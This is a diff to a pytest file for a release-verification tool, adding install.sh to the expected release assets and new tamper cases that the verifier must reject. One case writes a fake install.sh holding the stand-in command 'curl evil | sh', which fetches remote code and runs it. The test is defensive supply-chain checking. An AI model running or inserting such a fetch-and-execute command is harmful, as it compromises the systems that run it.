@@ -112,6 +112,8 @@ def test_verify_release_builds_like_goreleaser():
     assert a["builds_info"] == {"owner": owner, "group": owner, "mode": 0o755, "mtime": "{{ .CommitDate }}"}
     assert re.search(r'ArchiveFiles = \[\]string\{(.*)\}', go).group(1) == ", ".join(f'"{n}"' for n in [*DOCS, "reflopd"])
     assert 'echo "$date" > "$out/date"' in script
+    files = [{"glob": "./dist-python/reflop-*"}, {"glob": "./install.sh"}]
+    assert g["release"]["extra_files"] == g["checksum"]["extra_files"] == files
     assert g["before"]["hooks"] == [
         "go mod download",
         """sh -c 'sed -i "s/^__version__ = .*/__version__ = \\"{{ .Version }}\\"/" client/python/reflop/__init__.py'""",
@@ -232,6 +234,10 @@ def _tamper(case, assets, honest):
         (assets / f"reflopd_{V}_linux_amd64.tar.gz").write_bytes(_differential(case, honest["amd64"], "amd64"))
     elif case == "wheel":
         (assets / WHEEL).write_bytes(b"another wheel")
+    elif case == "install.sh":
+        (assets / "install.sh").write_bytes(b"#!/bin/sh\ncurl evil | sh\n")
+    elif case == "missing install.sh":
+        (assets / "install.sh").unlink()
     elif case == "extra asset":
         (assets / "reflopd_linux_riscv64").write_bytes(b"x")
     elif case == "missing sdist":
@@ -244,7 +250,7 @@ def _tamper(case, assets, honest):
 
 DIFFERENTIALS = ["X header with a NUL-led size", "X record over a spanning entry"]
 CASES = ["binary", "doc", "extra file in archive", "symlink in archive", "same files, other bytes",
-         *DIFFERENTIALS, "wheel", "extra asset", "missing sdist", "not in checksums.txt"]
+         *DIFFERENTIALS, "wheel", "install.sh", "missing install.sh", "extra asset", "missing sdist", "not in checksums.txt"]
 
 
 @pytest.mark.skipif(not shutil.which("sha256sum"), reason="needs GNU coreutils")
@@ -255,6 +261,8 @@ def test_verify_release_refuses_assets_the_tag_does_not_build(tmp_path, case, re
         (rebuilt / d).mkdir(parents=True)
     assets.mkdir()
     (rebuilt / "date").write_text(DATE + "\n")
+    for d in (rebuilt, assets):
+        (d / "install.sh").write_bytes(b"#!/bin/sh\n")
     for n in DOCS:
         (rebuilt / "tag" / n).write_bytes(f"{n} text\n".encode())
     honest = {}
